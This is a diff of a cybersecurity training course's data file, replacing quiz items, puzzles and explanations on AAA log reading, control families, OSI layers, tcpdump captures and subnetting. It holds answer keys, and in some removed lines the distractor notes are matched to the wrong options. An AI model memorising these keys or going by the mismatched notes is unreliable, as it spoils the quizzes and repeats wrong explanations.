-        { q: "You must write one recall line that captures the AAA decision points from this module's auth.log artifact. Which is it?", o: ["Authentication fails first, then authorization is re-checked after every command", "Claim, proof, permission: 'authentication failure' means bad proof, 'command not allowed' means denied command", "Identification and authorization happen at login; authentication happens per command", "sudo owns all three gates, so sshd lines are irrelevant to AAA analysis"], a: 1, why: "The artifact shows both failure types for one identity; the compressed rule must separate the proof gate from the permission gate.", d: {"0":"Tempting because the two failure types do interleave in the log — but authentication is not 're-checked after every command'; each sudo invocation runs its own gates. The recall line must separate proof from permission, not sequence them.","2":"This is the compressed rule that matches the artifact: two failure types, one identity — 'authentication failure' names bad proof, 'command not allowed' names a denied command after good proof.","3":"Tempting because login and sudo feel like one flow — but the artifact shows authentication at sudo time (09:14:10) separate from login; collapsing the gates into two locations misstates where each runs."} },
-      ],
+      "challenge": [
+        {
+          "q": "The Q2 control review lists 'badge-in-only rack aisle, door sensor logs entries'. An auditor labels it 'technical' because of the sensor. What is wrong with that?",
+          "o": [
+            "Sensors are administrative because they follow written policy",
+            "The badge and door physically block entry; the sensor only logs it, so the control family is physical",
+            "Door sensors only count as physical when paired with cameras",
+            "It should be tagged with all three families at once"
+          ],
+          "a": 1,
+          "why": "Classify by what actually stops the event. The badge door blocks physical entry; the sensor just records openings.",
+          "d": {
+            "0": "Administrative controls are written policies and procedures, not hardware sensors.",
+            "2": "A door lock or badge reader is a physical control on its own, with or without cameras.",
+            "3": "Tagging every control with all three families hides which mechanism actually enforces security."
+          }
+        },
+        {
+          "q": "In ticket INC-2026-0412, the nightly backup copied the corrupt disk image offsite at 04:11. Which statement is true?",
+          "o": [
+            "Availability is fully solved because a copy exists offsite",
+            "It copied already-corrupt data, so it cannot serve as a trustworthy restore point",
+            "It is a confidentiality breach because the backup left the building",
+            "Backups can never read from a failing RAID array"
+          ],
+          "a": 1,
+          "why": "A backup taken after corruption starts simply copies the corruption. Only a verified pre-failure backup restores integrity.",
+          "d": {
+            "0": "Having an offsite copy does not help if the bytes inside that copy are already corrupt.",
+            "2": "Sending backups to your own offsite vault is normal recovery behavior, not an unauthorized leak.",
+            "3": "The log shows the backup job did read and copy the corrupt image before RAID fully took it offline."
+          }
+        },
+        {
+          "q": "sudo logs 'svc_backup : command not allowed ; COMMAND=/usr/bin/systemctl restart nginx' and a minute later logs 'USER=root ; COMMAND=/usr/bin/rsync'. What do those two lines prove?",
+          "o": [
+            "Authentication is broken for svc_backup because one command failed",
+            "Authentication worked and authorization is per-command: systemctl was denied, rsync was allowed",
+            "Someone edited /etc/sudoers between the two commands",
+            "rsync ran as root by accident after systemctl failed"
+          ],
+          "a": 1,
+          "why": "One verified user getting denied on one command and approved on another is how per-command sudoers authorization works.",
+          "d": {
+            "0": "'command not allowed' is an authorization rejection, not a broken password or key.",
+            "2": "Nothing shows a config edit; the same sudoers file can allow rsync while denying systemctl.",
+            "3": "sudo checks each command independently; a prior denial never accidentally grants the next command."
+          }
+        },
+        {
+          "q": "A scan finds end-of-life MySQL 5.7.40 on port 3306 and an exposed RDP port 3389 on a public host. Which should you close first and why?",
+          "o": [
+            "MySQL first because databases always outrank remote login services",
+            "RDP first because public port 3389 is attacked nonstop and gives full host control if breached",
+            "Neither because both services use encryption",
+            "MySQL first because 5.7.40 is older than RDP"
+          ],
+          "a": 1,
+          "why": "Prioritize by likelihood times impact: public RDP is hit constantly by automated attacks and grants full server control. Close MySQL right after.",
+          "d": {
+            "0": "Risk ranking depends on likelihood and impact, not a blanket rule that databases always go first.",
+            "2": "Encryption protects data in transit; it does not stop brute-force logins or unpatched service bugs.",
+            "3": "Software age alone does not outweigh immediate full-host remote access exposure."
+          }
+        },
+        {
+          "q": "Which one-line summary accurately captures the AAA log clues from this module?",
+          "o": [
+            "Authentication fails first, then authorization re-checks the password on every command",
+            "Claim, prove, permit: 'authentication failure' means bad proof, 'command not allowed' means denied permission",
+            "Identification and authorization happen at login; authentication happens later",
+            "sudo owns all three gates, so sshd logs do not matter"
+          ],
+          "a": 1,
+          "why": "Separating bad proof (authentication failure) from blocked policy (command not allowed) tells you which gate failed.",
+          "d": {
+            "0": "Authorization checks policy rules, not passwords.",
+            "2": "Authentication (proving identity) always comes before authorization (checking permissions).",
+            "3": "sshd handles remote login authentication, while sudo handles privilege escalation afterward."
+          }
+        }
+      ]
     },
     {
-      id: "networking",
-      title: "Networking Essentials",
-      code: "NET",
-      skill: "Decode a tcpdump line into its OSI layers and state which port, protocol, and host pair it shows",
-      blurb: "Packets, addresses, names, ports — the four facts every alert eventually reduces to.",
-      tags: "osi tcpip models ip addressing subnetting cidr dns records a cname mx ttl ports tcp udp protocols handshake",
-      subs: [
+      "id": "networking",
+      "title": "Networking Essentials",
+      "code": "NET",
+      "skill": "Decode a tcpdump line into its OSI layers and state which port, protocol, and host pair it shows",
+      "blurb": "Packets, addresses, names, ports: the four facts every alert eventually reduces to.",
+      "tags": "osi tcpip models ip addressing subnetting cidr dns records a cname mx ttl ports tcp udp protocols handshake",
+      "subs": [
         {
-          id: "models", title: "OSI & TCP/IP models", mins: 12,
-          puzzle: {"q":"A teammate ran tcpdump during an outage and reported: 'The server is fine - I see its SYN-ACKs leaving.' The client's HTTP logs show zero requests. Both are telling the truth:\n12:41:07.881267 IP 10.0.4.11.80 > 10.0.0.23.51244: Flags [S.]\n12:41:09.000001 IP 10.0.4.11.80 > 10.0.0.23.51244: Flags [S.]\n...then nothing until [R] from the client\nWhat sits between the two truths?","hint":"SYN-ACK proves the server answered. What does the client's [R] — reset — say happened to the rest of the conversation?","answer":"The handshake's first reply left the server, but the connection never completed — the client's reset says the following packets died somewhere on the path: a stateful middlebox, a NAT timeout, or asymmetric routing. 'Layer 4 replies exist' is not 'layer 7 works'. This lesson exists so a capture can tell you WHICH layer actually failed."},
-          analogy: {"model":"The OSI layers are a postal service: you write a letter (application), it goes into a stamped, addressed envelope (transport, then network), inside a truck on a route (link). Each layer adds exactly one wrapper, and the receiver unwraps in reverse.","breaks":"Postal wrappers are opened in strict order by one receiver at the end; on a network, intermediate devices deliberately read and rewrite only SOME layers — a router reads layer 3 and nothing above, a firewall may reach layer 7. And the layers are a model, not physical boxes: one tcpdump line shows three layers at once, which no envelope ever does."},
-          practice: {"worked":"Decode the artifact's line 1: 'IP 10.0.0.23.51244 > 10.0.4.11.80: Flags [S], seq 82111, win 64240'. Narrate layer by layer: (1) 'IP 10.0.0.23 > 10.0.4.11' — the network layer: which hosts. (2) '.51244 > .80' — the transport layer: which processes, client-ephemeral to server-well-known. (3) 'Flags [S]' — transport state: a SYN, first packet of the handshake, no payload. (4) Nothing here is layer 7 — no data has flowed yet. The skill is naming what a line DOES contain and refusing to infer what it does not.","step2":"Now line 2: 'IP 10.0.4.11.80 > 10.0.0.23.51244: Flags [S.], seq 991, ack 82112'. Direction and flags are decoded (server to client, SYN-ACK). Complete only the final step: what does 'ack 82112' prove about what the server received, and which handshake step is still missing?","step2sol":"ack 82112 is the client's sequence plus one — proof the server received the client's SYN (82111) intact. Missing: the client's final ACK, Flags [.], which is the third line; until it arrives the connection is half-open.","step3":"Half-done: you have established lines 1-3 are the handshake and line 4's 'seq 1:119' spans 118 payload bytes. Finish the analysis: state which OSI layers line 4 lets you read, and give the one observation that proves the payload is HTTP rather than merely something on port 80.","step3sol":"Line 4 spans layer 3 (IP addresses), layer 4 (ports, flags, byte range), and layer 7 (the payload itself). Proof of HTTP: the payload text 'GET /login HTTP/1.1' — a method line with an HTTP version. Port 80 is only a hint; payload content is the evidence.","blank":"You are handed a fresh 40-line capture during a 'the API is down' incident. In four sentences, write your reading plan: which flags you count first, what a completed handshake with no [P.] lines would tell you, what an unfinished handshake would tell you, and which single layer you would open the ticket against in each case."},
-          critique: {"brief":"A teammate filed the firewall change below claiming it 'filters web traffic at layer 7'. One conceptual error will mislead the whole change review.","code":"# firewall change request CHG-2201\nrule add: allow tcp 203.0.113.50 any -> any 443\njustification: \"port 443 is HTTPS, so this rule filters\n web traffic at layer 7 - only valid HTTP requests pass.\"","fix":"The flaw: port-based rules operate at layers 3-4 — addresses, ports, flags. A layer 7 filter inspects payload (URLs, headers, methods), which is a WAF or reverse-proxy function; this rule passes ANY bytes arriving on 443, including a TLS tunnel carrying anything at all. The assumption that broke it: well-known port equals protocol content. Fix: relabel the change as an L4 allow, and if L7 filtering is the goal, name the proxy or WAF control that actually performs it."},
-          intro: `<p>The 7-layer OSI model and the 4-layer TCP/IP stack describe the same trip: bits to frames to packets to segments to application data. Analysts use OSI mostly as vocabulary — 'layer 2 problem', 'layer 7 attack' — and TCP/IP for what actually runs. A packet capture shows all the layers at once, which is what makes it the best teaching artifact.</p>`,
-          explain: `<div class="explain"><h4>What the models are for</h4><p>Both models decompose networking into layers with narrow interfaces, so one layer can change without breaking the others: swap Ethernet for Wi-Fi and TCP never notices. OSI defines seven layers — physical, data link, network, transport, session, presentation, application — and survives mainly as vocabulary: a layer 2 problem is switching or MAC trouble, a layer 7 attack targets application logic such as SQL injection. TCP/IP collapses the same trip into four practical layers: link, internet, transport, application. Mnemonic for OSI bottom-up: Please Do Not Throw Sausage Pizza Away.</p><h4>Encapsulation and decapsulation</h4><p>On the sending side, application data is wrapped by the transport layer into segments (ports, sequence numbers), by the network layer into packets (source and destination IP), and by the link layer into frames (MAC addresses, frame check sequence). The receiving side reverses it — decapsulation — each layer stripping its header and acting on it: the link layer verifies the checksum, the network layer routes, the transport layer reassembles order and acknowledges. A tcpdump line shows several layers at once because the capture sits between them: one line gives the packet (IP addresses), the segment (ports, flags), and with -e the frame too.</p><h4>Real-world usage</h4><ul><li>Firewalls and ACLs filter at layers 3 and 4, on addresses and ports; WAFs and reverse proxies operate at layer 7 where URLs, headers, and bodies live.</li><li>Switches forward frames by MAC at layer 2; routers forward packets by IP at layer 3 — which is exactly why a router joins subnets and a switch does not.</li><li>Wireshark's protocol column is the decapsulation stack rendered innermost last.</li></ul><h4>Pitfalls and exam traps</h4><ul><li>OSI layers 5 and 6 rarely appear as separate products; TLS is usually drawn at the 6/7 boundary. Exams accept that only if you name the function: encryption, compression, and formatting.</li><li>The models describe communication, not security zones — a DMZ is not a layer.</li><li>Encapsulation order is the planted trap: the frame is outermost, the payload innermost. Know what wraps what without hesitating.</li></ul></div>`,
-          simple: { title: "Wrapped layer by layer", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="260" y="8" width="200" height="26" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="26" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">L7 DATA</text><rect x="260" y="40" width="200" height="26" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="58" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">L4 SEGMENT</text><rect x="260" y="72" width="200" height="26" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="90" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">L3 PACKET</text><rect x="260" y="104" width="200" height="26" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="122" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">L2 FRAME</text></svg>` },
-          artifact: {
-            caption: "tcpdump -nn -i eth0 — one HTTP request, layer by layer",
-            type: "terminal",
-            body: `$ tcpdump -nn -i eth0 -c 4 host 10.0.0.23 and port 80\n<span class="cm"># frame: MACs (L2) | packet: IPs (L3) | segment: ports, flags (L4) | payload: HTTP (L7)</span>\n12:41:07.881203 IP 10.0.0.23.51244 &gt; 10.0.4.11.80: Flags [S], seq 82111, win 64240\n12:41:07.881267 IP 10.0.4.11.80 &gt; 10.0.0.23.51244: Flags [S.], seq 991, ack 82112\n12:41:07.881540 IP 10.0.0.23.51244 &gt; 10.0.4.11.80: Flags [.], ack 992, win 64240\n<span class="hl">12:41:07.882110 IP 10.0.0.23.51244 &gt; 10.0.4.11.80: Flags [P.], seq 1:119, ack 1, win 64240</span>\n<span class="cm"># line 4 payload: "GET /login HTTP/1.1"</span>`,
-            notes: `<p><span class="an">Read</span>The first three lines are the TCP three-way handshake — SYN, SYN-ACK, ACK — and carry no application data. The fourth carries the payload; <strong>seq 1:119</strong> is relative byte numbering for 118 bytes of HTTP. The <code>[S.]</code> on line 2 marks SYN plus ACK from the server side.</p>`,
+          "id": "models",
+          "title": "OSI & TCP/IP models",
+          "mins": 12,
+          "puzzle": {
+            "q": "During an outage, a teammate ran tcpdump (a packet capture tool) and said: 'The server is fine, I see SYN-ACK packets leaving.' Yet the user's browser still timed out. What did the teammate forget to check?",
+            "hint": "A TCP handshake has three steps: SYN, SYN-ACK, and ACK. Did the third packet ever come back?",
+            "answer": "Seeing SYN-ACK leave the server only proves the server replied. If a firewall along the return path dropped the SYN-ACK, the client never got it and never sent the final ACK to finish the handshake."
           },
-          diagram: {
-            title: "Encapsulation: each layer wraps the next",
-            svg: `<svg viewBox="0 0 720 200" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="40" width="680" height="120" fill="none" stroke="hsl(217 32% 30%)"/><text x="40" y="62" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">L2 frame  MAC 52:54:00:11:22:33 → 52:54:00:aa:bb:cc</text><rect x="40" y="72" width="640" height="80" fill="none" stroke="hsl(217 32% 30%)"/><text x="60" y="94" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">L3 packet  10.0.0.23 → 10.0.4.11</text><rect x="60" y="104" width="600" height="40" fill="none" stroke="hsl(142 76% 36%)"/><text x="80" y="120" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">L4 segment  ports 51244 → 80  Flags [P.]</text><text x="80" y="138" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">L7 payload  "GET /login HTTP/1.1"</text></svg>`,
+          "analogy": {
+            "model": "Think of network layers like mailing a package: your message is Layer 7 (Application), the apartment/port number is Layer 4 (Transport), the street IP address is Layer 3 (Network), and the local delivery truck using MAC addresses is Layer 2 (Data Link).",
+            "breaks": "Real traffic does not always follow neat textbook boxes. Firewalls, load balancers, and VPNs inspect or re-wrap multiple layers at once, so use the model as a troubleshooting map rather than rigid law."
           },
-          recall: `tcpdump prints L3 as 'IP', L4 as ports and flags, L7 as payload text. [S] SYN, [S.] SYN-ACK, [.] ACK, [P.] push with data.`,
-          quiz: [
-            { q: "Line 2 of the capture reads '10.0.4.11.80 > 10.0.0.23.51244: Flags [S.]'. Which layers does that single line let you read?", o: ["Layer 2 only — the Flags field is an Ethernet frame type marker", "Layer 3 (IP addresses on both sides) and layer 4 (port 80, SYN-ACK flag)", "Layer 7 — [S.] means the server began sending the HTTP response body", "Layer 1 — tcpdump reports signal-level timing on handshake lines"], a: 1, why: "Addresses are the network layer, ports and TCP flags the transport layer; no payload means nothing from layer 7 is visible yet.", d: {"0":"Tempting because Flags feels frame-ish — but flags are TCP fields, layer 4; Ethernet frame data needs tcpdump -e. The line's visible fields already name their layers, starting with 'IP'.","2":"Tempting because the line names the web server's port — but [S.] carries no payload: a SYN-ACK exists to set up the connection. HTTP bodies can only follow a completed handshake.","3":"Tempting because tcpdump is close to the wire — but layer 1 is signal and framing, and tcpdump prints decoded headers. Build the habit: read each field and name its layer."} },
-            { q: "A colleague says 'the app is down, nothing in the HTTP logs.' tcpdump on the server shows only [S] from clients and no [S.] replies at all. Where does the failure sit?", o: ["Layer 7 — the application receives requests and refuses to answer them", "Layer 4 — SYN arrives, SYN-ACK never leaves; check the host firewall or listen backlog", "Layer 2 — the MAC addresses on the client frames must be wrong", "Layer 6 — the TLS certificates must have expired at the same time"], a: 1, why: "A silent server during the handshake means the connection dies before any application code runs — that is a transport-layer reachability fault.", d: {"0":"Tempting because the app is the thing that is 'down' — but if the application were receiving and refusing requests, you would see completed handshakes followed by resets or errors, not silence at the SYN-ACK stage. The failure is upstream of the app.","2":"This reads the capture correctly: SYN in, no SYN-ACK out means the TCP handshake dies before any application code runs — a transport-layer reachability fault.","3":"Tempting because MAC problems are real — but wrong MACs would prevent the SYN from arriving at all, and the capture shows SYNs arriving. Follow the packet to the last point it was observed."} },
-            { q: "In the artifact's final line, what does 'seq 1:119' tell you that the three handshake lines do not?", o: ["The connection retransmitted 119 packets since it opened", "Application payload is flowing — 118 bytes sent, the first data past the handshake", "The receive window collapsed to 119 bytes and the sender is throttling", "The server acknowledged 119 separate segments in one packet"], a: 1, why: "Relative sequence 1:119 covers 118 payload bytes; handshake lines carry no payload, only connection setup.", d: {"0":"Tempting because 119 is a big number and retransmits are common — but retransmission shows as repeated sequence ranges, not as 'seq 1:119', which is relative numbering on an established flow. Reread what the range notation spans.","2":"This is the payload signal: relative sequence 1:119 covers 118 bytes of application data — the first traffic past the handshake, which the three setup lines by definition lack.","3":"Tempting because the win field sits right next to it — but the window is printed separately (64240); the seq range says nothing about the receiver's window. Do not merge two different TCP fields."} },
-            {"q":"The critique's firewall rule (allow tcp any -> 203.0.113.50 443) goes to review. Classifying it with the control-family vocabulary from the fundamentals module: what family is it, and at which OSI layers does its enforcement actually operate?","o":["Administrative control, enforced at layer 7","Technical control, enforced at layers 3-4 — it matches addresses, ports, and flags, and never inspects content","Physical control, enforced at layer 2 — it gates the wire itself","Technical control, enforced at layer 7 — port 443 makes it an HTTPS inspector"],"a":1,"why":"The rule is enforced by a system — technical — on addresses, ports, and TCP flags: the network and transport layers. Naming both the family and the layer is the habit this pairing rewards: 'technical' without a layer hides what the control can and cannot see, which is exactly how L4 rules get mislabeled as content filters.","d":{"0":"Tempting because the rule implements a written intent — but a deployed rule enforced by an appliance is technical by the mechanism test; and no rule matching only on port can reach layer 7.","2":"Tempting because firewalls sit near the wire — but a firewall parses packets, it does not gate a door; layer 2 belongs to switches and NICs. Ask which header fields the rule actually reads.","3":"Tempting because port 443 signals HTTPS intent — but the rule passes whatever bytes arrive on 443, tunnel contents included. Content inspection requires a different device, not a different port number."}},
-          ],
+          "practice": {
+            "worked": "Look at line 2 of the tcpdump capture: '10.0.4.11.80 > 10.0.0.23.51244: Flags [S.]'. Step 1: The IP addresses (10.0.4.11 and 10.0.0.23) are Layer 3. Step 2: The ports (80 and 51244) and TCP flag [S.] (SYN-ACK) are Layer 4. Step 3: There is no HTTP payload yet, so Layer 7 has not started.",
+            "step2": "A server receives [S] (SYN) packets from a client, but never sends back [S.] (SYN-ACK), and nothing appears in the web app log. Which layer is failing?",
+            "step2sol": "Layer 4 (Transport). The packet reached the server's IP (Layer 3 worked), but the port is blocked by a host firewall or no service is listening on that port.",
+            "step3": "In line 4 of the capture, you see 'seq 1:119' right after the handshake. What changed compared to lines 1 through 3?",
+            "step3sol": "The TCP handshake is done and Layer 7 application data (118 bytes) is now moving between client and server.",
+            "blank": "Walk through all 4 lines of the tcpdump artifact. For each line, name who is talking (client or server), what TCP flag is set, and what stage of the connection it represents."
+          },
+          "critique": {
+            "brief": "Someone submitted a firewall change request to allow HTTPS traffic. Spot the dangerous mistake in the rule.",
+            "code": "# firewall change request CHG-2201\nrule add: allow tcp 203.0.113.50 any -> any 443\njustification: \"port 443 is encrypted HTTPS, so it is safe\"",
+            "fix": "Two flaws here. First, the rule allows 203.0.113.50 to connect out to ANY destination on port 443 (great for malware data theft), and if the direction was meant to be inbound, it is backwards. Second, port 443 encryption does not make traffic safe: attackers hide malware and stolen data inside HTTPS all the time. Fix: specify exact source and destination IPs."
+          },
+          "intro": "<p>Network traffic is wrapped in layers, like a letter inside an envelope inside a delivery truck. The <strong>OSI</strong> (7-layer) and <strong>TCP/IP</strong> (4-layer) models help you pinpoint where a connection broke: hardware, IP routing, ports, or the app itself. When something fails, you stop guessing and check the exact layer where packets stop.</p>",
+          "explain": "<div class=\"explain\"><h4>The layers you actually troubleshoot every day</h4><p>The OSI model has 7 layers, and TCP/IP groups them into 4. In daily security work, four layers do almost all the heavy lifting:</p><ul><li><strong>Layer 2 (Data Link)</strong>: local network delivery using MAC addresses (switches and Wi-Fi).</li><li><strong>Layer 3 (Network)</strong>: routing packets across networks using IP addresses (routers).</li><li><strong>Layer 4 (Transport)</strong>: delivering traffic to the right app using ports and protocols like TCP (reliable, with a 3-way handshake: <code>SYN</code>, <code>SYN-ACK</code>, <code>ACK</code>) or UDP (fast, no handshake).</li><li><strong>Layer 7 (Application)</strong>: the actual app protocol, such as HTTP, DNS, or SSH.</li></ul><h4>Reading a packet capture</h4><p>In the <code>tcpdump</code> artifact, lines 1 to 3 show the TCP 3-way handshake: client sends <code>[S]</code> (SYN), server replies <code>[S.]</code> (SYN-ACK), client confirms <code>[.]</code> (ACK). Line 4 shows <code>seq 1:119</code>, meaning 118 bytes of real Layer 7 application data just started flowing.</p><h4>Common traps</h4><ul><li>If the app log is empty, do not assume the app is broken. Check Layer 3 and Layer 4 first: if the TCP handshake never finishes, the app never even sees a request.</li><li>A standard Layer 3/4 firewall checks IPs and ports, not what is inside encrypted Layer 7 payloads.</li></ul></div>",
+          "simple": {
+            "title": "Wrapped layer by layer",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"260\" y=\"8\" width=\"200\" height=\"26\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"360\" y=\"26\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">L7 DATA</text><rect x=\"260\" y=\"40\" width=\"200\" height=\"26\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"58\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">L4 SEGMENT</text><rect x=\"260\" y=\"72\" width=\"200\" height=\"26\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"90\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">L3 PACKET</text><rect x=\"260\" y=\"104\" width=\"200\" height=\"26\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"122\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">L2 FRAME</text></svg>"
+          },
+          "artifact": {
+            "caption": "tcpdump -nn -i eth0: one HTTP request, layer by layer",
+            "type": "terminal",
+            "body": "$ tcpdump -nn -i eth0 -c 4 host 10.0.0.23 and port 80\n<span class=\"cm\"># frame: MACs (L2) | packet: IPs (L3) | segment: ports, flags (L4) | payload: HTTP (L7)</span>\n12:41:07.881203 IP 10.0.0.23.51244 &gt; 10.0.4.11.80: Flags [S], seq 82111, win 64240\n12:41:07.881267 IP 10.0.4.11.80 &gt; 10.0.0.23.51244: Flags [S.], seq 991, ack 82112\n12:41:07.881540 IP 10.0.0.23.51244 &gt; 10.0.4.11.80: Flags [.], ack 992, win 64240\n<span class=\"hl\">12:41:07.882110 IP 10.0.0.23.51244 &gt; 10.0.4.11.80: Flags [P.], seq 1:119, ack 1, win 64240</span>\n<span class=\"cm\"># line 4 payload: \"GET /login HTTP/1.1\"</span>",
+            "notes": "<p><span class=\"an\">Read</span>The first three lines are the TCP three-way handshake: SYN, SYN-ACK, ACK: and carry no application data. The fourth carries the payload; <strong>seq 1:119</strong> is relative byte numbering for 118 bytes of HTTP. The <code>[S.]</code> on line 2 marks SYN plus ACK from the server side.</p>"
+          },
+          "diagram": {
+            "title": "Encapsulation: each layer wraps the next",
+            "svg": "<svg viewBox=\"0 0 720 200\" role=\"img\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"20\" y=\"40\" width=\"680\" height=\"120\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"40\" y=\"62\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">L2 frame  MAC 52:54:00:11:22:33 → 52:54:00:aa:bb:cc</text><rect x=\"40\" y=\"72\" width=\"640\" height=\"80\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"60\" y=\"94\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">L3 packet  10.0.0.23 → 10.0.4.11</text><rect x=\"60\" y=\"104\" width=\"600\" height=\"40\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"80\" y=\"120\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">L4 segment  ports 51244 → 80  Flags [P.]</text><text x=\"80\" y=\"138\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">L7 payload  \"GET /login HTTP/1.1\"</text></svg>"
+          },
+          "recall": "L2 = MACs (local), L3 = IPs (routing), L4 = ports & TCP handshake (SYN/SYN-ACK/ACK), L7 = app data. Check lower layers before blaming the app.",
+          "quiz": [
+            {
+              "q": "Line 2 of the capture reads '10.0.4.11.80 > 10.0.0.23.51244: Flags [S.]'. Which layers are visible in that line?",
+              "o": [
+                "Layer 2 (MAC addresses) and Layer 7 (HTTP headers)",
+                "Layer 3 (IP addresses) and Layer 4 (ports and the TCP SYN-ACK flag)",
+                "Layer 1 (cable voltage) and Layer 2 (Ethernet frame)",
+                "Layer 7 only, because port 80 always means HTTP text"
+              ],
+              "a": 1,
+              "why": "The IP addresses belong to Layer 3, while port 80, port 51244, and the [S.] (SYN-ACK) flag belong to Layer 4.",
+              "d": {
+                "0": "This line shows neither MAC addresses nor HTTP payload headers.",
+                "2": "tcpdump without -e does not print Layer 2 MAC headers, and it cannot see Layer 1 electrical signals.",
+                "3": "Port 80 is a Layer 4 TCP port number, and no Layer 7 HTTP bytes are in the handshake packet."
+              }
+            },
+            {
+              "q": "A teammate says, 'The web app is down, there is nothing in the HTTP logs.' tcpdump on the server shows incoming [S] packets, but no [S.] replies. Where should you look first?",
+              "o": [
+                "Layer 7: rewrite the web app code",
+                "Layer 4: check the host firewall or whether the web server is actually listening on that port",
+                "Layer 1: replace the Ethernet cable",
+                "Layer 3: the server has no IP address"
+              ],
+              "a": 1,
+              "why": "Incoming SYN packets prove Layer 1 to 3 work. Missing SYN-ACK replies point straight to Layer 4 (host firewall or stopped listener).",
+              "d": {
+                "0": "The app never received a completed connection, so the bug is below Layer 7.",
+                "2": "If the cable were dead, incoming SYN packets would never arrive on the server.",
+                "3": "Packets reached the server's IP address, so Layer 3 routing to the host succeeded."
+              }
+            },
+            {
+              "q": "In the artifact's last line, what does 'seq 1:119' tell you that the first three lines do not?",
+              "o": [
+                "The connection was reset by the server",
+                "Application data is now flowing: 118 bytes of payload after the handshake",
+                "The client is throttling down to 119 bytes per second",
+                "The packet was dropped by a router"
+              ],
+              "a": 1,
+              "why": "Sequence range 1:119 means 118 bytes of actual application data were sent after the 3-way handshake finished.",
+              "d": {
+                "0": "A reset uses the [R] flag, not a sequence payload range.",
+                "2": "seq 1:119 measures the byte range in this segment, not a speed limit.",
+                "3": "A capture showing the packet on the wire means it was sent, not dropped by a router."
+              }
+            },
+            {
+              "q": "A firewall rule allows TCP traffic to 203.0.113.50 on port 443. How do you classify that rule?",
+              "o": [
+                "An administrative control at Layer 7",
+                "A technical control enforced at Layers 3 and 4 (IPs, ports, and TCP flags)",
+                "A physical control at Layer 1",
+                "A detective control that only logs traffic"
+              ],
+              "a": 1,
+              "why": "A packet-filtering firewall is a technical control that matches Layer 3 IP addresses and Layer 4 ports/protocols.",
+              "d": {
+                "0": "Firewall rules are enforced by software/hardware (technical) and match IPs and ports (L3/L4), not written policy.",
+                "2": "Firewalls filter network packets, not physical access to cables or rooms.",
+                "3": "An allow/deny firewall rule actively permits or blocks traffic (preventive), not just logging."
+              }
+            }
+          ]
         },
         {
-          id: "ip", title: "IP addressing & subnetting", mins: 12,
-          puzzle: {"q":"An admin 'improved' the firewall by widening one rule, and three weeks later a database in a network nobody mentioned was reached from outside. The change:\nbefore: allow tcp 10.0.7.20/32 3306\nafter:  allow tcp 10.0.0.0/8   3306\nHow did 10.0.0.0/8 reach networks the admin never visualized?","hint":"Write 10.0.4.11 and 10.0.7.20 in binary under the /8 mask. What do they share?","answer":"A /8 matches every address beginning 10. — 10.0.4.11, 10.0.7.20, and hundreds of subnets the admin never pictured. The wide rule silently covers networks meant to be excluded because prefix matching is bit arithmetic, not dotted-number intuition. This lesson is about seeing the prefix split, not just the numbers."},
-          analogy: {"model":"A subnet mask splits street from house: 10.0.4.0/24 is '4th Street in the 10.0 district' and the last octet picks the house. A /8 is 'the whole district' — any rule written about one street now governs every street in it.","breaks":"Real streets are geographically ordered; IP subnets group only by shared bits, so 10.0.4.0/24 and 10.200.0.0/16 are 'neighbors' under a /8 despite looking unrelated. Houses also cannot sit on two streets, but overlapping prefixes are normal and resolved by longest match — the road grid has no equivalent of that tie-break."},
-          practice: {"worked":"The artifact: eth0 is 10.0.4.1/24 and the table holds '10.0.7.0/24 via 10.0.4.9'. A packet for 10.0.7.20 arrives. Narrate the lookup: (1) Candidate: connected 10.0.4.0/24? No — the third octet differs (4 vs 7) inside the /24's 24 matched bits. (2) Candidate: static 10.0.7.0/24? Yes — 24 leading bits match. (3) Candidate: default 0.0.0.0/0? Matches everything, with zero matched bits. (4) Longest prefix wins: /24 beats /0 regardless of table order. Signal: count matched bits, never table position.","step2":"Now eth1's 172.16.8.1/16. The prefix arithmetic is half-done for you: /16 leaves 16 host bits, so 2^16 = 65536 total addresses. Complete only the final step: subtract the two reserved addresses, name them, and point at the artifact line that prints one of them.","step2sol":"65534 usable — 172.16.0.1 through 172.16.255.254. Reserved: the network address 172.16.0.0 (all host bits zero) and the broadcast 172.16.255.255 (all host bits one). The artifact's 'brd 172.16.255.255' line literally prints the broadcast.","step3":"Half-done: a packet for 172.16.9.5 arrives, and you know the connected /16 delivers it directly on eth1. Finish it: state exactly which fact about the /16 prefix makes .9.5 'on-link', and give the one command that prints the kernel's routing decision with no 